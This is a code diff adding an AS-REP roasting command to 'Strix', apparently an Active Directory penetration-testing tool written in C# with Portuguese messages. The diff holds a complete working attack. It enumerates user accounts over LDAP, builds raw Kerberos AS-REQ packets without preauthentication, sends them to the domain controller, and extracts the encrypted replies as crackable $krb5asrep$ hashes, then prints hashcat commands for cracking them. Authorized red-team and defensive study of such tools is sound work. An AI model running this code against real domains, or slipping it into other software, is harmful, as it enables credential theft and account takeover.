@@ -69,6 +69,9 @@ namespace Strix
                 case "asrep":
                     FindASREPRoastable();
                     break;
+                case "rep":
+                    ASRep(args);
+                    break;
                 case "delegations":
                     FindDelegations();
                     break;
@@ -140,7 +143,8 @@ namespace Strix
             Console.WriteLine("  Kerberos & Delegacoes:");
             Console.WriteLine("    Strix.exe kerberoast  (Contas alvo de Kerberoasting)");
             Console.WriteLine("    Strix.exe roast  (Realizar tentativa de Kerberoasting)");
-            Console.WriteLine("    Strix.exe asrep       (Contas com AS-REP Roasting)");
+            Console.WriteLine("    Strix.exe asrep       (Contas alvo de AS-REP Roasting)");
+            Console.WriteLine("    Strix.exe rep       (Realizar tentativa de AS-REP Roasting)");
             Console.WriteLine("    Strix.exe delegations (Unconstrained, Constrained, RBCD)");
             Console.WriteLine("  Exploração de ACLs:");
             Console.WriteLine("    Strix.exe setpassword (Setar senha para uma conta)");
@@ -1246,6 +1250,679 @@ namespace Strix
             catch { }
 
             return "Unknown";
+        }
+
+        public static void ASRep(string[] args)
+        {
+            Dictionary<string, string> a = new Dictionary<string, string>(StringComparer.OrdinalIgnoreCase);
+            int start = args != null && args.Length > 0 &&
+                args[0].Equals("rep", StringComparison.OrdinalIgnoreCase) ? 1 : 0;
+
+            if (args != null)
+            {
+                for (int i = start; i < args.Length; i++)
+                {
+                    string arg = args[i];
+                    if (string.IsNullOrEmpty(arg) || !arg.StartsWith("/")) continue;
+
+                    int p = arg.IndexOf(':');
+                    a[arg.Substring(0, p < 0 ? arg.Length : p).ToLowerInvariant()] =
+                        p < 0 ? "True" : arg.Substring(p + 1).Trim('"');
+                }
+            }
+
+            if (a.Count == 0 || a.ContainsKey("/help"))
+            {
+                Console.WriteLine("    Strix.exe asrep");
+                Console.WriteLine();
+                Console.WriteLine("  Parameters:");
+                Console.WriteLine("    /help                 Menu de ajuda");
+                Console.WriteLine("    /all                  Consultar contas habilitadas via LDAP");
+                Console.WriteLine("    /user:<username>      Consultar um usuario diretamente");
+                Console.WriteLine("    /users:<list/file>    Consultar multiplos usuarios ou arquivo");
+                Console.WriteLine("    /domain:<domain>      Especificar o dominio");
+                Console.WriteLine("    /dc:<hostname>        Especificar o Domain Controller");
+                Console.WriteLine("    /ou:<DN>              Especificar um DN base de pesquisa");
+                Console.WriteLine("    /ldapfilter:<filter>  Filtro LDAP adicional");
+                Console.WriteLine("    /creduser:DOM\\user   Credencial LDAP");
+                Console.WriteLine("    /credpassword:<pass>  Senha da credencial LDAP");
+                Console.WriteLine("    /ldaps                Utilizar LDAPS");
+                Console.WriteLine("    /stats                Apenas enumerar alvos");
+                Console.WriteLine("    /simple               Exibir apenas o hash");
+                Console.WriteLine("    /outfile:<path>       Salvar hashes em arquivo");
+                Console.WriteLine("    /resultlimit:<n>      Limitar resultados LDAP");
+                Console.WriteLine("    /delay:<ms>           Intervalo entre solicitacoes");
+                return;
+            }
+
+            bool all = a.ContainsKey("/all");
+            bool simple = a.ContainsKey("/simple");
+            bool stats = a.ContainsKey("/stats");
+            bool ldaps = a.ContainsKey("/ldaps");
+
+            int selections = (all ? 1 : 0) + (a.ContainsKey("/user") ? 1 : 0) +
+                (a.ContainsKey("/users") ? 1 : 0);
+
+            if (selections != 1)
+            {
+                Console.WriteLine("[X] Especifique apenas um alvo: /all, /user ou /users.");
+                return;
+            }
+
+            string user = a.ContainsKey("/user") ? a["/user"] : "";
+            string domain = a.ContainsKey("/domain") ? a["/domain"] : "";
+            string dc = a.ContainsKey("/dc") ? a["/dc"] : "";
+            string ou = a.ContainsKey("/ou") ? a["/ou"] : "";
+            string filter = a.ContainsKey("/ldapfilter") ? a["/ldapfilter"] : "";
+            string outfile = a.ContainsKey("/outfile") ? a["/outfile"] : "";
+
+            int delay = 0, limit = 0;
+
+            if (a.ContainsKey("/delay") &&
+                (!Int32.TryParse(a["/delay"], out delay) || delay < 0 || delay == 0 && a["/delay"] == "True"))
+            {
+                Console.WriteLine("[X] Valor invalido para /delay.");
+                return;
+            }
+
+            if (delay > 0 && delay < 100)
+            {
+                Console.WriteLine("[X] Utilize /delay com valor igual ou superior a 100 ms.");
+                return;
+            }
+
+            if (a.ContainsKey("/resultlimit") &&
+                (!Int32.TryParse(a["/resultlimit"], out limit) || limit < 0))
+            {
+                Console.WriteLine("[X] Valor invalido para /resultlimit.");
+                return;
+            }
+
+            System.Net.NetworkCredential credential = null;
+
+            if (a.ContainsKey("/creduser"))
+            {
+                if (!a.ContainsKey("/credpassword"))
+                {
+                    Console.WriteLine("[X] /credpassword e obrigatorio com /creduser.");
+                    return;
+                }
+
+                string[] parts = a["/creduser"].Split('\\');
+
+                if (parts.Length != 2 || parts[0].Length == 0 || parts[1].Length == 0)
+                {
+                    Console.WriteLine("[X] Use /creduser no formato dominio\\usuario.");
+                    return;
+                }
+
+                credential = new System.Net.NetworkCredential(
+                    parts[1], a["/credpassword"], parts[0]);
+            }
+
+            List<string> targets = new List<string>();
+
+            if (a.ContainsKey("/user"))
+            {
+                if (String.IsNullOrWhiteSpace(user))
+                {
+                    Console.WriteLine("[X] Informe um usuario valido.");
+                    return;
+                }
+
+                targets.Add(user);
+            }
+            else if (a.ContainsKey("/users"))
+            {
+                string raw = a["/users"];
+
+                if (File.Exists(raw))
+                {
+                    foreach (string line in File.ReadAllLines(raw))
+                        if (!String.IsNullOrWhiteSpace(line))
+                            targets.Add(line.Trim());
+                }
+                else
+                {
+                    foreach (string item in raw.Split(','))
+                        if (!String.IsNullOrWhiteSpace(item))
+                            targets.Add(item.Trim());
+                }
+
+                if (targets.Count == 0)
+                {
+                    Console.WriteLine("[X] Nenhum usuario informado.");
+                    return;
+                }
+            }
+
+            if (String.IsNullOrEmpty(domain))
+            {
+                try
+                {
+                    domain = System.DirectoryServices.ActiveDirectory.Domain.GetCurrentDomain().Name;
+                }
+                catch (Exception ex)
+                {
+                    Console.WriteLine("[X] Nao foi possivel detectar o dominio: " + ex.Message);
+                    Console.WriteLine("[X] Especifique /domain:<dominio>.");
+                    return;
+                }
+            }
+
+            if (String.IsNullOrEmpty(dc))
+            {
+                try
+                {
+                    System.DirectoryServices.ActiveDirectory.Domain current =
+                        System.DirectoryServices.ActiveDirectory.Domain.GetCurrentDomain();
+
+                    if (!current.Name.Equals(domain, StringComparison.OrdinalIgnoreCase))
+                    {
+                        Console.WriteLine("[X] Informe /dc para utilizar outro dominio.");
+                        return;
+                    }
+
+                    dc = current.PdcRoleOwner.Name;
+                }
+                catch (Exception ex)
+                {
+                    Console.WriteLine("[X] Nao foi possivel localizar o DC: " + ex.Message);
+                    Console.WriteLine("[X] Especifique /dc:<hostname>.");
+                    return;
+                }
+            }
+
+            string realm = domain.ToUpperInvariant();
+
+            Console.WriteLine("[*] Dominio alvo         : " + domain);
+            Console.WriteLine("[*] DC                   : " + dc);
+
+            if (all)
+            {
+                Console.WriteLine("[*] Metodo               : LDAP + AS-REQ");
+                if (ldaps) Console.WriteLine("[*] LDAP                 : LDAPS");
+            }
+            else
+            {
+                Console.WriteLine("[*] Metodo               : AS-REQ direto");
+                Console.WriteLine("[*] Usuarios alvo        : " + String.Join(", ", targets.ToArray()));
+            }
+
+            Console.WriteLine();
+
+            if (all)
+            {
+                try
+                {
+                    string dn = ou;
+
+                    if (String.IsNullOrEmpty(dn))
+                    {
+                        List<string> dcParts = new List<string>();
+                        foreach (string part in domain.Split('.'))
+                            dcParts.Add("DC=" + part);
+
+                        dn = String.Join(",", dcParts.ToArray());
+                    }
+
+                    string path = "LDAP://" + dc + (ldaps ? ":636" : "") + "/" + dn;
+
+                    using (DirectoryEntry entry = credential == null
+                        ? new DirectoryEntry(path)
+                        : new DirectoryEntry(path,
+                            credential.Domain + "\\" + credential.UserName,
+                            credential.Password))
+                    using (DirectorySearcher searcher = new DirectorySearcher(entry))
+                    {
+                        string ldap = "(&(objectCategory=person)(objectClass=user)" +
+                            "(!(userAccountControl:1.2.840.113556.1.4.803:=2)))";
+
+                        if (!String.IsNullOrEmpty(filter))
+                            ldap = "(&" + ldap + filter.Trim() + ")";
+
+                        searcher.Filter = ldap;
+                        searcher.PageSize = 1000;
+                        searcher.PropertiesToLoad.Add("samaccountname");
+
+                        if (limit > 0) searcher.SizeLimit = limit;
+
+                        using (SearchResultCollection results = searcher.FindAll())
+                        {
+                            foreach (SearchResult result in results)
+                            {
+                                if (result.Properties.Contains("samaccountname") &&
+                                    result.Properties["samaccountname"].Count > 0)
+                                {
+                                    string sam = result.Properties["samaccountname"][0].ToString();
+                                    if (!String.IsNullOrEmpty(sam)) targets.Add(sam);
+                                }
+                            }
+                        }
+                    }
+                }
+                catch (Exception ex)
+                {
+                    Console.WriteLine("[X] Erro ao consultar LDAP: " + ex.Message);
+                    return;
+                }
+            }
+
+            List<string> uniqueTargets = new List<string>();
+            HashSet<string> seenTargets = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
+
+            foreach (string target in targets)
+            {
+                if (seenTargets.Add(target))
+                    uniqueTargets.Add(target);
+            }
+
+            targets = uniqueTargets;
+
+            if (targets.Count == 0)
+            {
+                Console.WriteLine("[!] Nenhuma conta encontrada.");
+                return;
+            }
+
+            Console.WriteLine("[*] Total de usuarios: " + targets.Count);
+
+            if (stats)
+            {
+                foreach (string target in targets)
+                    Console.WriteLine("    - " + target);
+
+                Console.WriteLine("\r\n[*] /stats informado - nenhuma solicitacao AS-REQ foi enviada.");
+                return;
+            }
+
+            List<string> hashes = new List<string>();
+
+            foreach (string target in targets)
+            {
+                string sam = target;
+
+                if (sam.IndexOf('\\') >= 0)
+                    sam = sam.Substring(sam.LastIndexOf('\\') + 1);
+
+                if (sam.IndexOf('@') >= 0)
+                    sam = sam.Substring(0, sam.IndexOf('@'));
+
+                Console.WriteLine("[*] Solicitando AS-REP para '" + sam + "'...");
+
+                try
+                {
+                    byte[] response = AsrepSend(dc, AsrepBuildRequest(sam, realm));
+                    AsrepNode root = AsrepRead(response, new int[] { 0 });
+
+                    if (root.Tag == 0x7E)
+                    {
+                        AsrepNode seq = root.Children.Count > 0 ? root.Children[0] : null;
+                        AsrepNode code = AsrepContext(seq, 6);
+
+                        int error = code == null ? -1 : AsrepInteger(code.Children[0]);
+
+                        string message =
+                            error == 6 ? "KDC_ERR_C_PRINCIPAL_UNKNOWN" :
+                            error == 25 ? "KDC_ERR_PREAUTH_REQUIRED" :
+                            error == 24 ? "KDC_ERR_PREAUTH_FAILED" :
+                            "KRB-ERROR " + error;
+
+                        Console.WriteLine("    [-] " + message + "\r\n");
+                        continue;
+                    }
+
+                    if (root.Tag != 0x6B)
+                    {
+                        Console.WriteLine("    [X] Resposta inesperada: 0x" +
+                            root.Tag.ToString("X2") + "\r\n");
+                        continue;
+                    }
+
+                    AsrepNode sequence = root.Children[0];
+                    AsrepNode encContext = AsrepContext(sequence, 6);
+
+                    if (encContext == null || encContext.Children.Count == 0)
+                        throw new Exception("Campo enc-part ausente.");
+
+                    AsrepNode encrypted = encContext.Children[0];
+                    AsrepNode etypeNode = AsrepContext(encrypted, 0);
+                    AsrepNode cipherNode = AsrepContext(encrypted, 2);
+
+                    if (etypeNode == null || cipherNode == null)
+                        throw new Exception("Campos etype/cipher ausentes.");
+
+                    int etype = AsrepInteger(etypeNode.Children[0]);
+                    byte[] cipher = AsrepContextValue(cipherNode);
+
+                    if (cipher == null || cipher.Length == 0)
+                        throw new Exception("Cipher vazio.");
+
+                    string hash;
+
+                    if (etype == 23)
+                    {
+                        if (cipher.Length <= 16)
+                            throw new Exception("Cipher RC4 invalido.");
+
+                        byte[] checksum = new byte[16];
+                        byte[] edata = new byte[cipher.Length - 16];
+
+                        Array.Copy(cipher, 0, checksum, 0, 16);
+                        Array.Copy(cipher, 16, edata, 0, edata.Length);
+
+                        hash = "$krb5asrep$23$" + sam + "@" + realm + ":" +
+                            AsrepHex(checksum) + "$" + AsrepHex(edata);
+                    }
+                    else if (etype == 17 || etype == 18)
+                    {
+                        if (cipher.Length <= 12)
+                            throw new Exception("Cipher AES invalido.");
+
+                        int length = cipher.Length - 12;
+                        byte[] edata = new byte[length];
+                        byte[] checksum = new byte[12];
+
+                        Array.Copy(cipher, 0, edata, 0, length);
+                        Array.Copy(cipher, length, checksum, 0, 12);
+
+                        hash = "$krb5asrep$" + etype + "$" + sam + "$" +
+                            realm + "$" + AsrepHex(checksum) + "$" + AsrepHex(edata);
+                    }
+                    else
+                    {
+                        Console.WriteLine("    [!] EType nao suportado: " + etype + "\r\n");
+                        continue;
+                    }
+
+                    Console.WriteLine("    [+] AS-REP recebido.");
+                    Console.WriteLine("    [+] EType: " + etype);
+
+                    hashes.Add(simple ? sam + ":" + hash : hash);
+
+                    if (String.IsNullOrEmpty(outfile))
+                        Console.WriteLine("\r\n" + (simple ? sam + ":" + hash : hash) + "\r\n");
+                }
+                catch (Exception ex)
+                {
+                    Console.WriteLine("    [X] Erro: " + ex.Message + "\r\n");
+                }
+
+                if (delay > 0) Thread.Sleep(delay);
+            }
+
+            if (!String.IsNullOrEmpty(outfile))
+            {
+                try
+                {
+                    File.WriteAllLines(outfile, hashes.ToArray());
+                    Console.WriteLine("\r\n[*] " + hashes.Count + " hash(es) gravado(s) em: " + outfile);
+                }
+                catch (Exception ex)
+                {
+                    Console.WriteLine("[X] Erro ao salvar arquivo: " + ex.Message);
+                }
+            }
+
+            Console.WriteLine("[*] AS-REP recebido(s): " + hashes.Count);
+
+            if (hashes.Count > 0)
+            {
+                Console.WriteLine("[*] Hashcat:");
+                Console.WriteLine("    RC4    : hashcat -m 18200 hashes.txt wordlist.txt");
+                Console.WriteLine("    AES128 : hashcat -m 32100 hashes.txt wordlist.txt");
+                Console.WriteLine("    AES256 : hashcat -m 32200 hashes.txt wordlist.txt");
+            }
+        }
+
+        /* AS-REP helpers */
+
+        private class AsrepNode
+        {
+            public byte Tag;
+            public byte[] Content;
+            public List<AsrepNode> Children = new List<AsrepNode>();
+        }
+
+        private static byte[] AsrepDer(int tag, byte[] data)
+        {
+            List<byte> result = new List<byte>();
+            result.Add((byte)tag);
+
+            int length = data.Length;
+
+            if (length < 128)
+                result.Add((byte)length);
+            else
+            {
+                List<byte> bytes = new List<byte>();
+                while (length > 0)
+                {
+                    bytes.Insert(0, (byte)(length & 0xFF));
+                    length >>= 8;
+                }
+
+                result.Add((byte)(0x80 | bytes.Count));
+                result.AddRange(bytes);
+            }
+
+            result.AddRange(data);
+            return result.ToArray();
+        }
+
+        private static byte[] AsrepJoin(params byte[][] items)
+        {
+            List<byte> result = new List<byte>();
+            foreach (byte[] item in items) result.AddRange(item);
+            return result.ToArray();
+        }
+
+        private static byte[] AsrepSeq(byte[] data)
+        {
+            return AsrepDer(0x30, data);
+        }
+
+        private static byte[] AsrepCtx(int number, byte[] data)
+        {
+            return AsrepDer(0xA0 + number, data);
+        }
+
+        private static byte[] AsrepInt(int value)
+        {
+            List<byte> bytes = new List<byte>();
+
+            do
+            {
+                bytes.Insert(0, (byte)(value & 0xFF));
+                value >>= 8;
+            }
+            while (value > 0);
+
+            if ((bytes[0] & 0x80) != 0) bytes.Insert(0, 0);
+
+            return AsrepDer(0x02, bytes.ToArray());
+        }
+
+        private static byte[] AsrepString(string value)
+        {
+            return AsrepDer(0x1B, System.Text.Encoding.ASCII.GetBytes(value));
+        }
+
+        private static byte[] AsrepTime(DateTime value)
+        {
+            return AsrepDer(0x18,
+                System.Text.Encoding.ASCII.GetBytes(
+                    value.ToUniversalTime().ToString("yyyyMMddHHmmssZ")));
+        }
+
+        private static byte[] AsrepBuildRequest(string user, string realm)
+        {
+            byte[] cname = AsrepSeq(AsrepJoin(
+                AsrepCtx(0, AsrepInt(1)),
+                AsrepCtx(1, AsrepSeq(AsrepString(user)))));
+
+            byte[] sname = AsrepSeq(AsrepJoin(
+                AsrepCtx(0, AsrepInt(2)),
+                AsrepCtx(1, AsrepSeq(
+                    AsrepJoin(AsrepString("krbtgt"), AsrepString(realm))))));
+
+            byte[] options = AsrepDer(0x03, new byte[] { 0, 0, 0, 0, 0 });
+
+            byte[] random = new byte[4];
+
+            using (System.Security.Cryptography.RandomNumberGenerator rng =
+                System.Security.Cryptography.RandomNumberGenerator.Create())
+                rng.GetBytes(random);
+
+            int nonce = BitConverter.ToInt32(random, 0) & 0x7FFFFFFF;
+
+            byte[] body = AsrepSeq(AsrepJoin(
+                AsrepCtx(0, options),
+                AsrepCtx(1, cname),
+                AsrepCtx(2, AsrepString(realm)),
+                AsrepCtx(3, sname),
+                AsrepCtx(5, AsrepTime(DateTime.UtcNow.AddHours(10))),
+                AsrepCtx(7, AsrepInt(nonce)),
+                AsrepCtx(8, AsrepSeq(AsrepJoin(
+                    AsrepInt(23), AsrepInt(18), AsrepInt(17))))));
+
+            byte[] request = AsrepSeq(AsrepJoin(
+                AsrepCtx(1, AsrepInt(5)),
+                AsrepCtx(2, AsrepInt(10)),
+                AsrepCtx(4, body)));
+
+            return AsrepDer(0x6A, request);
+        }
+
+        private static byte[] AsrepSend(string hostname, byte[] request)
+        {
+            using (System.Net.Sockets.TcpClient client = new System.Net.Sockets.TcpClient())
+            {
+                client.SendTimeout = 10000;
+                client.ReceiveTimeout = 10000;
+                client.Connect(hostname, 88);
+
+                using (System.Net.Sockets.NetworkStream stream = client.GetStream())
+                {
+                    int length = request.Length;
+                    byte[] header = new byte[] {
+                        (byte)(length >> 24), (byte)(length >> 16),
+                        (byte)(length >> 8), (byte)length
+                    };
+
+                    stream.Write(header, 0, 4);
+                    stream.Write(request, 0, request.Length);
+
+                    AsrepReadExact(stream, header, 4);
+
+                    long responseLength =
+                        ((long)header[0] << 24) |
+                        ((long)header[1] << 16) |
+                        ((long)header[2] << 8) |
+                        header[3];
+
+                    if (responseLength <= 0 || responseLength > 1048576)
+                        throw new Exception("Tamanho de resposta Kerberos invalido.");
+
+                    byte[] response = new byte[(int)responseLength];
+                    AsrepReadExact(stream, response, response.Length);
+                    return response;
+                }
+            }
+        }
+
+        private static void AsrepReadExact(
+            System.Net.Sockets.NetworkStream stream, byte[] buffer, int length)
+        {
+            int received = 0;
+
+            while (received < length)
+            {
+                int count = stream.Read(buffer, received, length - received);
+                if (count <= 0) throw new Exception("Resposta Kerberos incompleta.");
+                received += count;
+            }
+        }
+
+        private static AsrepNode AsrepRead(byte[] data, int[] offset)
+        {
+            if (offset[0] + 2 > data.Length)
+                throw new Exception("ASN.1: estrutura incompleta.");
+
+            AsrepNode node = new AsrepNode();
+            node.Tag = data[offset[0]++];
+
+            int length = data[offset[0]++];
+
+            if ((length & 0x80) != 0)
+            {
+                int count = length & 0x7F;
+
+                if (count == 0 || count > 4 || offset[0] + count > data.Length)
+                    throw new Exception("ASN.1: tamanho invalido.");
+
+                length = 0;
+
+                for (int i = 0; i < count; i++)
+                    length = (length << 8) | data[offset[0]++];
+            }
+
+            if (length < 0 || offset[0] + length > data.Length)
+                throw new Exception("ASN.1: conteudo truncado.");
+
+            node.Content = new byte[length];
+            Array.Copy(data, offset[0], node.Content, 0, length);
+
+            int end = offset[0] + length;
+
+            if ((node.Tag & 0x20) != 0)
+            {
+                while (offset[0] < end)
+                    node.Children.Add(AsrepRead(data, offset));
+
+                if (offset[0] != end)
+                    throw new Exception("ASN.1: estrutura filha invalida.");
+            }
+            else
+            {
+                offset[0] = end;
+            }
+
+            return node;
+        }
+
+        private static AsrepNode AsrepContext(AsrepNode node, int number)
+        {
+            if (node == null) return null;
+
+            foreach (AsrepNode child in node.Children)
+                if (child.Tag == 0xA0 + number)
+                    return child;
+
+            return null;
+        }
+
+        private static byte[] AsrepContextValue(AsrepNode node)
+        {
+            if (node == null || node.Children.Count == 0) return null;
+            return node.Children[0].Content;
+        }
+
+        private static int AsrepInteger(AsrepNode node)
+        {
+            if (node == null || node.Content.Length == 0 || node.Content.Length > 4)
+                throw new Exception("ASN.1: INTEGER invalido.");
+
+            int value = 0;
+            foreach (byte b in node.Content)
+                value = (value << 8) | b;
+
+            return value;
+        }
+
+        private static string AsrepHex(byte[] data)
+        {
+            return BitConverter.ToString(data).Replace("-", "").ToLowerInvariant();
         }
 
         public static void FindDelegations()
